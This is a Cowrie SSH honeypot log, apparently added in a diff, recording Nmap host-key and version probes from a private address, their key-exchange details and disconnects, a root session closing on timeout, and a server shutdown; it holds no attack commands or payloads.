+2026-06-10T14:12:22.623415Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha1
+2026-06-10T14:12:22.623556Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha256
+2026-06-10T14:12:22.623772Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 10.154.13.192:55848 (10.154.13.43:2222) [session: 5394b629777a]
+2026-06-10T14:12:22.630890Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2026-06-10T14:12:22.631514Z [HoneyPotSSHTransport,21,10.154.13.192] Connection lost after 0.0 seconds
+2026-06-10T14:12:22.633054Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2026-06-10T14:12:22.633498Z [HoneyPotSSHTransport,22,10.154.13.192] Connection lost after 0.0 seconds
+2026-06-10T14:12:32.229968Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha1
+2026-06-10T14:12:32.232037Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha256
+2026-06-10T14:12:32.232337Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 10.154.13.192:56018 (10.154.13.43:2222) [session: c4665ce643f7]
+2026-06-10T14:12:32.234758Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha1
+2026-06-10T14:12:32.234853Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha256
+2026-06-10T14:12:32.234995Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 10.154.13.192:56024 (10.154.13.43:2222) [session: d4e21ebeff20]
+2026-06-10T14:12:32.235381Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha1
+2026-06-10T14:12:32.235455Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha256
+2026-06-10T14:12:32.235567Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 10.154.13.192:47354 (10.154.13.43:2222) [session: 6cbdc1365950]
+2026-06-10T14:12:32.235893Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha1
+2026-06-10T14:12:32.235947Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha256
+2026-06-10T14:12:32.236054Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 10.154.13.192:47358 (10.154.13.43:2222) [session: 813b0058cf3d]
+2026-06-10T14:12:32.242058Z [HoneyPotSSHTransport,26,10.154.13.192] Remote SSH version: SSH-1.5-Nmap-SSH1-Hostkey
+2026-06-10T14:12:32.243119Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2026-06-10T14:12:32.243196Z [HoneyPotSSHTransport,26,10.154.13.192] Connection lost after 0.0 seconds
+2026-06-10T14:12:32.243867Z [HoneyPotSSHTransport,23,10.154.13.192] Remote SSH version: SSH-1.5-Nmap-SSH1-Hostkey
+2026-06-10T14:12:32.245282Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2026-06-10T14:12:32.245371Z [HoneyPotSSHTransport,23,10.154.13.192] Connection lost after 0.0 seconds
+2026-06-10T14:12:32.245630Z [HoneyPotSSHTransport,24,10.154.13.192] Remote SSH version: SSH-1.5-NmapNSE_1.0
+2026-06-10T14:12:32.245869Z [HoneyPotSSHTransport,25,10.154.13.192] Remote SSH version: SSH-1.5-NmapNSE_1.0
+2026-06-10T14:12:32.246770Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2026-06-10T14:12:32.246876Z [HoneyPotSSHTransport,24,10.154.13.192] Connection lost after 0.0 seconds
+2026-06-10T14:12:32.247982Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2026-06-10T14:12:32.248069Z [HoneyPotSSHTransport,25,10.154.13.192] Connection lost after 0.0 seconds
+2026-06-10T14:12:32.255118Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha1
+2026-06-10T14:12:32.255360Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha256
+2026-06-10T14:12:32.256611Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 10.154.13.192:47370 (10.154.13.43:2222) [session: fa999836c122]
+2026-06-10T14:12:32.257165Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha1
+2026-06-10T14:12:32.257247Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha256
+2026-06-10T14:12:32.257475Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 10.154.13.192:56026 (10.154.13.43:2222) [session: a0c8445d38e8]
+2026-06-10T14:12:32.260983Z [HoneyPotSSHTransport,27,10.154.13.192] Remote SSH version: SSH-2.0-Nmap-SSH2-Hostkey
+2026-06-10T14:12:32.262845Z [HoneyPotSSHTransport,28,10.154.13.192] Remote SSH version: SSH-2.0-Nmap-SSH2-Hostkey
+2026-06-10T14:12:32.264390Z [HoneyPotSSHTransport,27,10.154.13.192] SSH client hassh fingerprint: e788c657d1a22971d5026526ffd2e918
+2026-06-10T14:12:32.265767Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] Disconnecting with error, code 3
+	reason: b"couldn't match all kex parts"
+2026-06-10T14:12:32.266775Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2026-06-10T14:12:32.266872Z [HoneyPotSSHTransport,27,10.154.13.192] Connection lost after 0.0 seconds
+2026-06-10T14:12:32.267345Z [HoneyPotSSHTransport,28,10.154.13.192] SSH client hassh fingerprint: e788c657d1a22971d5026526ffd2e918
+2026-06-10T14:12:32.268717Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] Disconnecting with error, code 3
+	reason: b"couldn't match all kex parts"
+2026-06-10T14:12:32.269905Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2026-06-10T14:12:32.270002Z [HoneyPotSSHTransport,28,10.154.13.192] Connection lost after 0.0 seconds
+2026-06-10T14:12:32.270953Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha1
+2026-06-10T14:12:32.271037Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha256
+2026-06-10T14:12:32.271237Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 10.154.13.192:47386 (10.154.13.43:2222) [session: 893a54c5a6ed]
+2026-06-10T14:12:32.271738Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha1
+2026-06-10T14:12:32.271792Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha256
+2026-06-10T14:12:32.271902Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 10.154.13.192:56042 (10.154.13.43:2222) [session: 6c0ed764a594]
+2026-06-10T14:12:32.275934Z [HoneyPotSSHTransport,29,10.154.13.192] Remote SSH version: SSH-2.0-Nmap-SSH2-Hostkey
+2026-06-10T14:12:32.277091Z [HoneyPotSSHTransport,30,10.154.13.192] Remote SSH version: SSH-2.0-Nmap-SSH2-Hostkey
+2026-06-10T14:12:32.278895Z [HoneyPotSSHTransport,29,10.154.13.192] SSH client hassh fingerprint: e788c657d1a22971d5026526ffd2e918
+2026-06-10T14:12:32.279431Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] kex alg=b'diffie-hellman-group14-sha1' key alg=b'ssh-rsa'
+2026-06-10T14:12:32.279854Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] outgoing: b'aes128-cbc' b'hmac-md5' b'none'
+2026-06-10T14:12:32.279941Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] incoming: b'aes128-cbc' b'hmac-md5' b'none'
+2026-06-10T14:12:32.280055Z [HoneyPotSSHTransport,30,10.154.13.192] SSH client hassh fingerprint: e788c657d1a22971d5026526ffd2e918
+2026-06-10T14:12:32.280478Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] kex alg=b'diffie-hellman-group14-sha1' key alg=b'ssh-rsa'
+2026-06-10T14:12:32.280533Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] outgoing: b'aes128-cbc' b'hmac-md5' b'none'
+2026-06-10T14:12:32.280589Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] incoming: b'aes128-cbc' b'hmac-md5' b'none'
+2026-06-10T14:12:32.356693Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2026-06-10T14:12:32.357339Z [HoneyPotSSHTransport,29,10.154.13.192] Connection lost after 0.1 seconds
+2026-06-10T14:12:32.359741Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2026-06-10T14:12:32.359907Z [HoneyPotSSHTransport,30,10.154.13.192] Connection lost after 0.1 seconds
+2026-06-10T14:12:32.360949Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha1
+2026-06-10T14:12:32.361039Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha256
+2026-06-10T14:12:32.361256Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 10.154.13.192:47392 (10.154.13.43:2222) [session: db06c2ddf74c]
+2026-06-10T14:12:32.361792Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha1
+2026-06-10T14:12:32.361881Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha256
+2026-06-10T14:12:32.362070Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 10.154.13.192:56050 (10.154.13.43:2222) [session: f4aa9378a47f]
+2026-06-10T14:12:32.365937Z [HoneyPotSSHTransport,31,10.154.13.192] Remote SSH version: SSH-2.0-Nmap-SSH2-Hostkey
+2026-06-10T14:12:32.368035Z [HoneyPotSSHTransport,32,10.154.13.192] Remote SSH version: SSH-2.0-Nmap-SSH2-Hostkey
+2026-06-10T14:12:32.369895Z [HoneyPotSSHTransport,31,10.154.13.192] SSH client hassh fingerprint: e788c657d1a22971d5026526ffd2e918
+2026-06-10T14:12:32.370932Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] kex alg=b'diffie-hellman-group14-sha1' key alg=b'ecdsa-sha2-nistp256'
+2026-06-10T14:12:32.371527Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] outgoing: b'aes128-cbc' b'hmac-md5' b'none'
+2026-06-10T14:12:32.371618Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] incoming: b'aes128-cbc' b'hmac-md5' b'none'
+2026-06-10T14:12:32.371809Z [HoneyPotSSHTransport,32,10.154.13.192] SSH client hassh fingerprint: e788c657d1a22971d5026526ffd2e918
+2026-06-10T14:12:32.372601Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] kex alg=b'diffie-hellman-group14-sha1' key alg=b'ecdsa-sha2-nistp256'
+2026-06-10T14:12:32.372684Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] outgoing: b'aes128-cbc' b'hmac-md5' b'none'
+2026-06-10T14:12:32.372760Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] incoming: b'aes128-cbc' b'hmac-md5' b'none'
+2026-06-10T14:12:32.470547Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2026-06-10T14:12:32.471126Z [HoneyPotSSHTransport,31,10.154.13.192] Connection lost after 0.1 seconds
+2026-06-10T14:12:32.473928Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha1
+2026-06-10T14:12:32.474079Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha256
+2026-06-10T14:12:32.474283Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 10.154.13.192:47404 (10.154.13.43:2222) [session: f7417f4fb606]
+2026-06-10T14:12:32.475597Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2026-06-10T14:12:32.476357Z [HoneyPotSSHTransport,32,10.154.13.192] Connection lost after 0.1 seconds
+2026-06-10T14:12:32.476704Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha1
+2026-06-10T14:12:32.476761Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha256
+2026-06-10T14:12:32.476904Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 10.154.13.192:56062 (10.154.13.43:2222) [session: 399d33f49810]
+2026-06-10T14:12:32.480392Z [HoneyPotSSHTransport,33,10.154.13.192] Remote SSH version: SSH-2.0-Nmap-SSH2-Hostkey
+2026-06-10T14:12:32.481575Z [HoneyPotSSHTransport,34,10.154.13.192] Remote SSH version: SSH-2.0-Nmap-SSH2-Hostkey
+2026-06-10T14:12:32.483514Z [HoneyPotSSHTransport,33,10.154.13.192] SSH client hassh fingerprint: e788c657d1a22971d5026526ffd2e918
+2026-06-10T14:12:32.484785Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] Disconnecting with error, code 3
+	reason: b"couldn't match all kex parts"
+2026-06-10T14:12:32.485792Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2026-06-10T14:12:32.485947Z [HoneyPotSSHTransport,33,10.154.13.192] Connection lost after 0.0 seconds
+2026-06-10T14:12:32.486467Z [HoneyPotSSHTransport,34,10.154.13.192] SSH client hassh fingerprint: e788c657d1a22971d5026526ffd2e918
+2026-06-10T14:12:32.487418Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] Disconnecting with error, code 3
+	reason: b"couldn't match all kex parts"
+2026-06-10T14:12:32.488672Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2026-06-10T14:12:32.488804Z [HoneyPotSSHTransport,34,10.154.13.192] Connection lost after 0.0 seconds
+2026-06-10T14:12:32.489948Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha1
+2026-06-10T14:12:32.490439Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha256
+2026-06-10T14:12:32.490645Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 10.154.13.192:47414 (10.154.13.43:2222) [session: fb1f875adc87]
+2026-06-10T14:12:32.491263Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha1
+2026-06-10T14:12:32.491341Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha256
+2026-06-10T14:12:32.491500Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 10.154.13.192:56078 (10.154.13.43:2222) [session: 01dad4024090]
+2026-06-10T14:12:32.495252Z [HoneyPotSSHTransport,35,10.154.13.192] Remote SSH version: SSH-2.0-Nmap-SSH2-Hostkey
+2026-06-10T14:12:32.497553Z [HoneyPotSSHTransport,36,10.154.13.192] Remote SSH version: SSH-2.0-Nmap-SSH2-Hostkey
+2026-06-10T14:12:32.500035Z [HoneyPotSSHTransport,35,10.154.13.192] SSH client hassh fingerprint: e788c657d1a22971d5026526ffd2e918
+2026-06-10T14:12:32.500901Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] Disconnecting with error, code 3
+	reason: b"couldn't match all kex parts"
+2026-06-10T14:12:32.501657Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2026-06-10T14:12:32.501734Z [HoneyPotSSHTransport,35,10.154.13.192] Connection lost after 0.0 seconds
+2026-06-10T14:12:32.502049Z [HoneyPotSSHTransport,36,10.154.13.192] SSH client hassh fingerprint: e788c657d1a22971d5026526ffd2e918
+2026-06-10T14:12:32.502562Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] Disconnecting with error, code 3
+	reason: b"couldn't match all kex parts"
+2026-06-10T14:12:32.503529Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2026-06-10T14:12:32.503642Z [HoneyPotSSHTransport,36,10.154.13.192] Connection lost after 0.0 seconds
+2026-06-10T14:12:32.506099Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha1
+2026-06-10T14:12:32.506238Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha256
+2026-06-10T14:12:32.506471Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 10.154.13.192:47428 (10.154.13.43:2222) [session: 21c17e5d4944]
+2026-06-10T14:12:32.506978Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha1
+2026-06-10T14:12:32.507056Z [cowrie.ssh.factory.CowrieSSHFactory] No moduli, no diffie-hellman-group-exchange-sha256
+2026-06-10T14:12:32.507231Z [cowrie.ssh.factory.CowrieSSHFactory] New connection: 10.154.13.192:56084 (10.154.13.43:2222) [session: da293e682f84]
+2026-06-10T14:12:32.511322Z [HoneyPotSSHTransport,37,10.154.13.192] Remote SSH version: SSH-2.0-Nmap-SSH2-Hostkey
+2026-06-10T14:12:32.512216Z [HoneyPotSSHTransport,38,10.154.13.192] Remote SSH version: SSH-2.0-Nmap-SSH2-Hostkey
+2026-06-10T14:12:32.513847Z [HoneyPotSSHTransport,37,10.154.13.192] SSH client hassh fingerprint: e788c657d1a22971d5026526ffd2e918
+2026-06-10T14:12:32.514369Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] kex alg=b'diffie-hellman-group14-sha1' key alg=b'ssh-ed25519'
+2026-06-10T14:12:32.514438Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] outgoing: b'aes128-cbc' b'hmac-md5' b'none'
+2026-06-10T14:12:32.514812Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] incoming: b'aes128-cbc' b'hmac-md5' b'none'
+2026-06-10T14:12:32.514950Z [HoneyPotSSHTransport,38,10.154.13.192] SSH client hassh fingerprint: e788c657d1a22971d5026526ffd2e918
+2026-06-10T14:12:32.515412Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] kex alg=b'diffie-hellman-group14-sha1' key alg=b'ssh-ed25519'
+2026-06-10T14:12:32.515474Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] outgoing: b'aes128-cbc' b'hmac-md5' b'none'
+2026-06-10T14:12:32.515526Z [cowrie.ssh.transport.HoneyPotSSHTransport#debug] incoming: b'aes128-cbc' b'hmac-md5' b'none'
+2026-06-10T14:12:32.586087Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2026-06-10T14:12:32.586760Z [HoneyPotSSHTransport,37,10.154.13.192] Connection lost after 0.1 seconds
+2026-06-10T14:12:32.589038Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2026-06-10T14:12:32.589227Z [HoneyPotSSHTransport,38,10.154.13.192] Connection lost after 0.1 seconds
+2026-06-10T14:13:06.673103Z [-] Timeout reached in HoneyPotSSHTransport
+2026-06-10T14:13:06.674509Z [HoneyPotSSHTransport,20,10.154.13.192] Closing TTY Log: var/lib/cowrie/tty/318c96795d4498dead5b84bd37ca8a1fa386ec8e7b5bc2b40833d69a28d0f7ef after 300.6 seconds
+2026-06-10T14:13:06.675800Z [HoneyPotSSHTransport,20,10.154.13.192] avatar root logging out
+2026-06-10T14:13:06.675969Z [cowrie.ssh.transport.HoneyPotSSHTransport#info] connection lost
+2026-06-10T14:13:06.676107Z [HoneyPotSSHTransport,20,10.154.13.192] Connection lost after 315.9 seconds
+2026-06-10T14:35:24.809506Z [twisted.internet.base#info] Received SIGTERM, shutting down.
+2026-06-10T14:35:24.822229Z [-] (TCP Port 2222 Closed)
+2026-06-10T14:35:24.830574Z [cowrie.ssh.factory.CowrieSSHFactory#info] Stopping factory <cowrie.ssh.factory.CowrieSSHFactory object at 0x7804d631f8c0>
+2026-06-10T14:35:24.842476Z [twisted.internet.base#info] Main loop terminated.
+2026-06-10T14:35:24.843507Z [twisted.scripts._twistd_unix.UnixAppLogger#info] Server Shut Down.
